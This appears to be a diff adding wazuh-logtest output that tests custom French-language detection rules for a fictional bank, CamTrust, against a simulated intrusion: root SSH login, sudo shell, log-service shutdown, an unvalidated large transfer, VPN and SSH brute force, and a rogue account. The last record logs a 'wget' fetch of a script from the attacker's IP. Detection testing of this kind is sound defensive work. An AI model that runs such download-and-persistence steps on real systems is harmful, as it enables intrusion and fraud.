@@ -1,0 +1,673 @@
+Starting wazuh-logtest v4.12.0
+Type one log per line
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:10:01 ubuntu-server sshd[4401]: Accepted password for root from 198.51.100.23 port 51234 ssh2'
+	timestamp: 'Dec 24 02:10:01'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'root'
+	srcip: '198.51.100.23'
+	srcport: '51234'
+
+**Phase 3: Completed filtering (rules).
+	id: '100101'
+	level: '8'
+	description: 'CamTrust - Connexion SSH reussie du compte root depuis 198.51.100.23.'
+	groups: '['camtrust', 'camtrust_ssh']'
+	firedtimes: '1'
+	mail: 'False'
+	mitre.id: '['T1078.003']'
+	mitre.tactic: '['Defense Evasion', 'Persistence', 'Privilege Escalation', 'Initial Access']'
+	mitre.technique: '['Local Accounts']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:10:05 ubuntu-server sshd[4402]: Accepted password for jkouam from 198.51.100.23 port 51235 ssh2'
+	timestamp: 'Dec 24 02:10:05'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'jkouam'
+	srcip: '198.51.100.23'
+	srcport: '51235'
+
+**Phase 3: Completed filtering (rules).
+	id: '5715'
+	level: '3'
+	description: 'sshd: authentication success.'
+	groups: '['syslog', 'sshd', 'authentication_success']'
+	firedtimes: '1'
+	gdpr: '['IV_32.2']'
+	gpg13: '['7.1', '7.2']'
+	hipaa: '['164.312.b']'
+	mail: 'False'
+	mitre.id: '['T1078', 'T1021']'
+	mitre.tactic: '['Defense Evasion', 'Persistence', 'Privilege Escalation', 'Initial Access', 'Lateral Movement']'
+	mitre.technique: '['Valid Accounts', 'Remote Services']'
+	nist_800_53: '['AU.14', 'AC.7']'
+	pci_dss: '['10.2.5']'
+	tsc: '['CC6.8', 'CC7.2', 'CC7.3']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:12:00 ubuntu-server sudo: jkouam : TTY=pts/1 ; PWD=/home/jkouam ; USER=root ; COMMAND=/bin/bash -i'
+	timestamp: 'Dec 24 02:12:00'
+	hostname: 'ubuntu-server'
+	program_name: 'sudo'
+
+**Phase 2: Completed decoding.
+	name: 'sudo'
+	parent: 'sudo'
+	ftscomment: 'First time user executed the sudo command'
+	command: '/bin/bash -i'
+	dstuser: 'root'
+	pwd: '/home/jkouam'
+	srcuser: 'jkouam'
+	tty: 'pts/1'
+
+**Phase 3: Completed filtering (rules).
+	id: '100102'
+	level: '9'
+	description: 'CamTrust - Elevation sudo vers un shell par jkouam.'
+	groups: '['camtrust', 'camtrust_sudo']'
+	firedtimes: '1'
+	mail: 'False'
+	mitre.id: '['T1548.003']'
+	mitre.tactic: '['Privilege Escalation', 'Defense Evasion']'
+	mitre.technique: '['Sudo and Sudo Caching']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:12:30 ubuntu-server sudo: jkouam : TTY=pts/1 ; PWD=/home/jkouam ; USER=root ; COMMAND=/usr/bin/apt update'
+	timestamp: 'Dec 24 02:12:30'
+	hostname: 'ubuntu-server'
+	program_name: 'sudo'
+
+**Phase 2: Completed decoding.
+	name: 'sudo'
+	parent: 'sudo'
+	ftscomment: 'First time user executed the sudo command'
+	command: '/usr/bin/apt update'
+	dstuser: 'root'
+	pwd: '/home/jkouam'
+	srcuser: 'jkouam'
+	tty: 'pts/1'
+
+**Phase 3: Completed filtering (rules).
+	id: '5402'
+	level: '3'
+	description: 'Successful sudo to ROOT executed.'
+	groups: '['syslog', 'sudo']'
+	firedtimes: '1'
+	gdpr: '['IV_32.2']'
+	gpg13: '['7.6', '7.8', '7.13']'
+	hipaa: '['164.312.b']'
+	mail: 'False'
+	mitre.id: '['T1548.003']'
+	mitre.tactic: '['Privilege Escalation', 'Defense Evasion']'
+	mitre.technique: '['Sudo and Sudo Caching']'
+	nist_800_53: '['AU.14', 'AC.7', 'AC.6']'
+	pci_dss: '['10.2.5', '10.2.2']'
+	tsc: '['CC6.8', 'CC7.2', 'CC7.3']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:13:00 ubuntu-server usermod[4500]: add 'jkouam' to group 'sudo''
+	timestamp: 'Dec 24 02:13:00'
+	hostname: 'ubuntu-server'
+	program_name: 'usermod'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-usermod'
+	srcuser: 'jkouam'
+
+**Phase 3: Completed filtering (rules).
+	id: '100103'
+	level: '10'
+	description: 'CamTrust - Ajout du compte jkouam au groupe sudo.'
+	groups: '['camtrust', 'camtrust_comptes']'
+	firedtimes: '1'
+	mail: 'False'
+	mitre.id: '['T1098']'
+	mitre.tactic: '['Persistence']'
+	mitre.technique: '['Account Manipulation']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:14:00 ubuntu-server systemd[1]: Stopping rsyslog.service - System Logging Service...'
+	timestamp: 'Dec 24 02:14:00'
+	hostname: 'ubuntu-server'
+	program_name: 'systemd'
+
+**Phase 2: Completed decoding.
+	name: 'systemd'
+
+**Phase 3: Completed filtering (rules).
+	id: '100104'
+	level: '12'
+	description: 'CamTrust - Arret du service de journalisation systeme.'
+	groups: '['camtrust', 'camtrust_journalisation']'
+	firedtimes: '1'
+	mail: 'True'
+	mitre.id: '['T1562.001']'
+	mitre.tactic: '['Defense Evasion']'
+	mitre.technique: '['Disable or Modify Tools']'
+**Alert to be generated.
+
+
+** Wazuh-Logtest: WARNING: Mitre Technique ID 'T1657' not found in database.
+
+**Phase 1: Completed pre-decoding.
+	full event: '2026-12-24T02:15:10Z cbs-app01 MODIF_BENEFICIAIRE ref=MB990001 user=jkouam src=198.51.100.23 compte=CM21-0042 montant=0 canal=api beneficiaire=CM21-7781 hors_plafond=false validation=aucune'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-cbs'
+	cbs_action: 'MODIF_BENEFICIAIRE'
+	cbs_beneficiaire: 'CM21-7781'
+	cbs_canal: 'api'
+	cbs_compte: 'CM21-0042'
+	cbs_hors_plafond: 'false'
+	cbs_montant: '0'
+	cbs_ref: 'MB990001'
+	cbs_user: 'jkouam'
+	cbs_validation: 'aucune'
+	srcip: '198.51.100.23'
+
+**Phase 3: Completed filtering (rules).
+	id: '100105'
+	level: '8'
+	description: 'CamTrust - Modification du beneficiaire du compte CM21-0042 via l'API par jkouam.'
+	groups: '['camtrust', 'camtrust_cbs']'
+	firedtimes: '1'
+	mail: 'False'
+**Alert to be generated.
+
+
+** Wazuh-Logtest: WARNING: Mitre Technique ID 'T1657' not found in database.
+
+**Phase 1: Completed pre-decoding.
+	full event: '2026-12-24T02:16:20Z cbs-app01 VIREMENT ref=TX990002 user=jkouam src=198.51.100.23 compte=CM21-0042 montant=8500000 canal=web beneficiaire=CM21-7781 hors_plafond=true validation=aucune'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-cbs'
+	cbs_action: 'VIREMENT'
+	cbs_beneficiaire: 'CM21-7781'
+	cbs_canal: 'web'
+	cbs_compte: 'CM21-0042'
+	cbs_hors_plafond: 'true'
+	cbs_montant: '8500000'
+	cbs_ref: 'TX990002'
+	cbs_user: 'jkouam'
+	cbs_validation: 'aucune'
+	srcip: '198.51.100.23'
+
+**Phase 3: Completed filtering (rules).
+	id: '100106'
+	level: '12'
+	description: 'CamTrust - Virement hors plafond de 8500000 FCFA du compte CM21-0042 sans validation superviseur.'
+	groups: '['camtrust', 'camtrust_cbs']'
+	firedtimes: '1'
+	mail: 'True'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: '2026-12-24T02:20:01Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-vpn'
+	srcip: '198.51.100.23'
+	vpn_action: 'FAIL'
+	vpn_method: 'password'
+	vpn_user: 'mkouam'
+
+**Phase 3: Completed filtering (rules).
+	id: '100107'
+	level: '4'
+	description: 'CamTrust - Echec d'authentification VPN pour mkouam depuis 198.51.100.23.'
+	groups: '['camtrust', 'camtrust_vpn']'
+	firedtimes: '1'
+	mail: 'False'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: '2026-12-24T02:20:05Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-vpn'
+	srcip: '198.51.100.23'
+	vpn_action: 'FAIL'
+	vpn_method: 'password'
+	vpn_user: 'mkouam'
+
+**Phase 3: Completed filtering (rules).
+	id: '100107'
+	level: '4'
+	description: 'CamTrust - Echec d'authentification VPN pour mkouam depuis 198.51.100.23.'
+	groups: '['camtrust', 'camtrust_vpn']'
+	firedtimes: '2'
+	mail: 'False'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: '2026-12-24T02:20:09Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-vpn'
+	srcip: '198.51.100.23'
+	vpn_action: 'FAIL'
+	vpn_method: 'password'
+	vpn_user: 'mkouam'
+
+**Phase 3: Completed filtering (rules).
+	id: '100107'
+	level: '4'
+	description: 'CamTrust - Echec d'authentification VPN pour mkouam depuis 198.51.100.23.'
+	groups: '['camtrust', 'camtrust_vpn']'
+	firedtimes: '3'
+	mail: 'False'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: '2026-12-24T02:20:14Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-vpn'
+	srcip: '198.51.100.23'
+	vpn_action: 'FAIL'
+	vpn_method: 'password'
+	vpn_user: 'mkouam'
+
+**Phase 3: Completed filtering (rules).
+	id: '100107'
+	level: '4'
+	description: 'CamTrust - Echec d'authentification VPN pour mkouam depuis 198.51.100.23.'
+	groups: '['camtrust', 'camtrust_vpn']'
+	firedtimes: '4'
+	mail: 'False'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: '2026-12-24T02:20:19Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-vpn'
+	srcip: '198.51.100.23'
+	vpn_action: 'FAIL'
+	vpn_method: 'password'
+	vpn_user: 'mkouam'
+
+**Phase 3: Completed filtering (rules).
+	id: '100109'
+	level: '8'
+	description: 'CamTrust - Echecs d'authentification VPN repetes depuis 198.51.100.23.'
+	groups: '['camtrust', 'camtrust_vpn']'
+	firedtimes: '1'
+	frequency: '5'
+	mail: 'False'
+	mitre.id: '['T1078']'
+	mitre.tactic: '['Defense Evasion', 'Persistence', 'Privilege Escalation', 'Initial Access']'
+	mitre.technique: '['Valid Accounts']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: '2026-12-24T02:20:25Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-vpn'
+	srcip: '198.51.100.23'
+	vpn_action: 'FAIL'
+	vpn_method: 'password'
+	vpn_user: 'mkouam'
+
+**Phase 3: Completed filtering (rules).
+	id: '100107'
+	level: '4'
+	description: 'CamTrust - Echec d'authentification VPN pour mkouam depuis 198.51.100.23.'
+	groups: '['camtrust', 'camtrust_vpn']'
+	firedtimes: '5'
+	mail: 'False'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: '2026-12-24T02:20:40Z vpn-gw01 AUTH_OK user=mkouam src=198.51.100.23 method=otp session=9c41d2'
+
+**Phase 2: Completed decoding.
+	name: 'camtrust-vpn'
+	srcip: '198.51.100.23'
+	vpn_action: 'OK'
+	vpn_method: 'otp'
+	vpn_user: 'mkouam'
+
+**Phase 3: Completed filtering (rules).
+	id: '100110'
+	level: '12'
+	description: 'CamTrust - Authentification VPN reussie pour mkouam apres plusieurs echecs depuis 198.51.100.23 : compte probablement compromis.'
+	groups: '['camtrust', 'camtrust_vpn']'
+	firedtimes: '1'
+	frequency: '5'
+	mail: 'True'
+	mitre.id: '['T1078']'
+	mitre.tactic: '['Defense Evasion', 'Persistence', 'Privilege Escalation', 'Initial Access']'
+	mitre.technique: '['Valid Accounts']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:30:01 ubuntu-server sshd[4601]: Failed password for operateur from 203.0.113.9 port 42001 ssh2'
+	timestamp: 'Dec 24 02:30:01'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'operateur'
+	srcip: '203.0.113.9'
+	srcport: '42001'
+
+**Phase 3: Completed filtering (rules).
+	id: '5760'
+	level: '5'
+	description: 'sshd: authentication failed.'
+	groups: '['syslog', 'sshd', 'authentication_failed']'
+	firedtimes: '1'
+	gdpr: '['IV_35.7.d', 'IV_32.2']'
+	gpg13: '['7.1']'
+	hipaa: '['164.312.b']'
+	mail: 'False'
+	mitre.id: '['T1110.001', 'T1021.004']'
+	mitre.tactic: '['Credential Access', 'Lateral Movement']'
+	mitre.technique: '['Password Guessing', 'SSH']'
+	nist_800_53: '['AU.14', 'AC.7']'
+	pci_dss: '['10.2.4', '10.2.5']'
+	tsc: '['CC6.1', 'CC6.8', 'CC7.2', 'CC7.3']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:30:03 ubuntu-server sshd[4602]: Failed password for operateur from 203.0.113.9 port 42002 ssh2'
+	timestamp: 'Dec 24 02:30:03'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'operateur'
+	srcip: '203.0.113.9'
+	srcport: '42002'
+
+**Phase 3: Completed filtering (rules).
+	id: '5760'
+	level: '5'
+	description: 'sshd: authentication failed.'
+	groups: '['syslog', 'sshd', 'authentication_failed']'
+	firedtimes: '2'
+	gdpr: '['IV_35.7.d', 'IV_32.2']'
+	gpg13: '['7.1']'
+	hipaa: '['164.312.b']'
+	mail: 'False'
+	mitre.id: '['T1110.001', 'T1021.004']'
+	mitre.tactic: '['Credential Access', 'Lateral Movement']'
+	mitre.technique: '['Password Guessing', 'SSH']'
+	nist_800_53: '['AU.14', 'AC.7']'
+	pci_dss: '['10.2.4', '10.2.5']'
+	tsc: '['CC6.1', 'CC6.8', 'CC7.2', 'CC7.3']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:30:06 ubuntu-server sshd[4603]: Failed password for operateur from 203.0.113.9 port 42003 ssh2'
+	timestamp: 'Dec 24 02:30:06'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'operateur'
+	srcip: '203.0.113.9'
+	srcport: '42003'
+
+**Phase 3: Completed filtering (rules).
+	id: '5760'
+	level: '5'
+	description: 'sshd: authentication failed.'
+	groups: '['syslog', 'sshd', 'authentication_failed']'
+	firedtimes: '3'
+	gdpr: '['IV_35.7.d', 'IV_32.2']'
+	gpg13: '['7.1']'
+	hipaa: '['164.312.b']'
+	mail: 'False'
+	mitre.id: '['T1110.001', 'T1021.004']'
+	mitre.tactic: '['Credential Access', 'Lateral Movement']'
+	mitre.technique: '['Password Guessing', 'SSH']'
+	nist_800_53: '['AU.14', 'AC.7']'
+	pci_dss: '['10.2.4', '10.2.5']'
+	tsc: '['CC6.1', 'CC6.8', 'CC7.2', 'CC7.3']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:30:08 ubuntu-server sshd[4604]: Failed password for operateur from 203.0.113.9 port 42004 ssh2'
+	timestamp: 'Dec 24 02:30:08'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'operateur'
+	srcip: '203.0.113.9'
+	srcport: '42004'
+
+**Phase 3: Completed filtering (rules).
+	id: '5760'
+	level: '5'
+	description: 'sshd: authentication failed.'
+	groups: '['syslog', 'sshd', 'authentication_failed']'
+	firedtimes: '4'
+	gdpr: '['IV_35.7.d', 'IV_32.2']'
+	gpg13: '['7.1']'
+	hipaa: '['164.312.b']'
+	mail: 'False'
+	mitre.id: '['T1110.001', 'T1021.004']'
+	mitre.tactic: '['Credential Access', 'Lateral Movement']'
+	mitre.technique: '['Password Guessing', 'SSH']'
+	nist_800_53: '['AU.14', 'AC.7']'
+	pci_dss: '['10.2.4', '10.2.5']'
+	tsc: '['CC6.1', 'CC6.8', 'CC7.2', 'CC7.3']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:30:11 ubuntu-server sshd[4605]: Failed password for operateur from 203.0.113.9 port 42005 ssh2'
+	timestamp: 'Dec 24 02:30:11'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'operateur'
+	srcip: '203.0.113.9'
+	srcport: '42005'
+
+**Phase 3: Completed filtering (rules).
+	id: '5760'
+	level: '5'
+	description: 'sshd: authentication failed.'
+	groups: '['syslog', 'sshd', 'authentication_failed']'
+	firedtimes: '5'
+	gdpr: '['IV_35.7.d', 'IV_32.2']'
+	gpg13: '['7.1']'
+	hipaa: '['164.312.b']'
+	mail: 'False'
+	mitre.id: '['T1110.001', 'T1021.004']'
+	mitre.tactic: '['Credential Access', 'Lateral Movement']'
+	mitre.technique: '['Password Guessing', 'SSH']'
+	nist_800_53: '['AU.14', 'AC.7']'
+	pci_dss: '['10.2.4', '10.2.5']'
+	tsc: '['CC6.1', 'CC6.8', 'CC7.2', 'CC7.3']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:30:13 ubuntu-server sshd[4606]: Failed password for operateur from 203.0.113.9 port 42006 ssh2'
+	timestamp: 'Dec 24 02:30:13'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'operateur'
+	srcip: '203.0.113.9'
+	srcport: '42006'
+
+**Phase 3: Completed filtering (rules).
+	id: '5760'
+	level: '5'
+	description: 'sshd: authentication failed.'
+	groups: '['syslog', 'sshd', 'authentication_failed']'
+	firedtimes: '6'
+	gdpr: '['IV_35.7.d', 'IV_32.2']'
+	gpg13: '['7.1']'
+	hipaa: '['164.312.b']'
+	mail: 'False'
+	mitre.id: '['T1110.001', 'T1021.004']'
+	mitre.tactic: '['Credential Access', 'Lateral Movement']'
+	mitre.technique: '['Password Guessing', 'SSH']'
+	nist_800_53: '['AU.14', 'AC.7']'
+	pci_dss: '['10.2.4', '10.2.5']'
+	tsc: '['CC6.1', 'CC6.8', 'CC7.2', 'CC7.3']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:30:16 ubuntu-server sshd[4607]: Failed password for operateur from 203.0.113.9 port 42007 ssh2'
+	timestamp: 'Dec 24 02:30:16'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'operateur'
+	srcip: '203.0.113.9'
+	srcport: '42007'
+
+**Phase 3: Completed filtering (rules).
+	id: '5760'
+	level: '5'
+	description: 'sshd: authentication failed.'
+	groups: '['syslog', 'sshd', 'authentication_failed']'
+	firedtimes: '7'
+	gdpr: '['IV_35.7.d', 'IV_32.2']'
+	gpg13: '['7.1']'
+	hipaa: '['164.312.b']'
+	mail: 'False'
+	mitre.id: '['T1110.001', 'T1021.004']'
+	mitre.tactic: '['Credential Access', 'Lateral Movement']'
+	mitre.technique: '['Password Guessing', 'SSH']'
+	nist_800_53: '['AU.14', 'AC.7']'
+	pci_dss: '['10.2.4', '10.2.5']'
+	tsc: '['CC6.1', 'CC6.8', 'CC7.2', 'CC7.3']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:30:18 ubuntu-server sshd[4608]: Failed password for operateur from 203.0.113.9 port 42008 ssh2'
+	timestamp: 'Dec 24 02:30:18'
+	hostname: 'ubuntu-server'
+	program_name: 'sshd'
+
+**Phase 2: Completed decoding.
+	name: 'sshd'
+	parent: 'sshd'
+	dstuser: 'operateur'
+	srcip: '203.0.113.9'
+	srcport: '42008'
+
+**Phase 3: Completed filtering (rules).
+	id: '100201'
+	level: '10'
+	description: 'CamTrust (Sigma SIG-01) - Force brute SSH depuis 203.0.113.9.'
+	groups: '['camtrust', 'camtrust_ssh']'
+	firedtimes: '1'
+	mail: 'False'
+	mitre.id: '['T1110.001']'
+	mitre.tactic: '['Credential Access']'
+	mitre.technique: '['Password Guessing']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'Dec 24 02:35:00 ubuntu-server useradd[4700]: new user: name=maintenance, UID=1002, GID=1002, home=/home/maintenance, shell=/bin/bash, from=none'
+	timestamp: 'Dec 24 02:35:00'
+	hostname: 'ubuntu-server'
+	program_name: 'useradd'
+
+**Phase 2: Completed decoding.
+	name: 'useradd'
+	parent: 'useradd'
+	dstuser: 'maintenance'
+	gid: '1002'
+	home: '/home/maintenance'
+	shell: '/bin/bash,'
+	uid: '1002'
+
+**Phase 3: Completed filtering (rules).
+	id: '100202'
+	level: '10'
+	description: 'CamTrust (Sigma SIG-02) - Creation du compte local maintenance.'
+	groups: '['camtrust', 'camtrust_comptes']'
+	firedtimes: '1'
+	mail: 'False'
+	mitre.id: '['T1136.001']'
+	mitre.tactic: '['Persistence']'
+	mitre.technique: '['Local Account']'
+**Alert to be generated.
+
+
+**Phase 1: Completed pre-decoding.
+	full event: 'type=EXECVE msg=audit(1766549720.552:5120): argc=3 a0="wget" a1="-qO" a2="http://198.51.100.23/a.sh"'
+
+**Phase 2: Completed decoding.
+	name: 'auditd'
+	audit.id: '5120'
+	audit.type: 'EXECVE'
+
+**Phase 3: Completed filtering (rules).
+	id: '100203'
+	level: '8'
+	description: 'CamTrust (Sigma SIG-03) - Telechargement d'un outil via wget ou curl.'
+	groups: '['camtrust', 'camtrust_outils']'
+	firedtimes: '1'
+	mail: 'False'
+	mitre.id: '['T1105']'
+	mitre.tactic: '['Command and Control']'
+	mitre.technique: '['Ingress Tool Transfer']'
+**Alert to be generated.
+
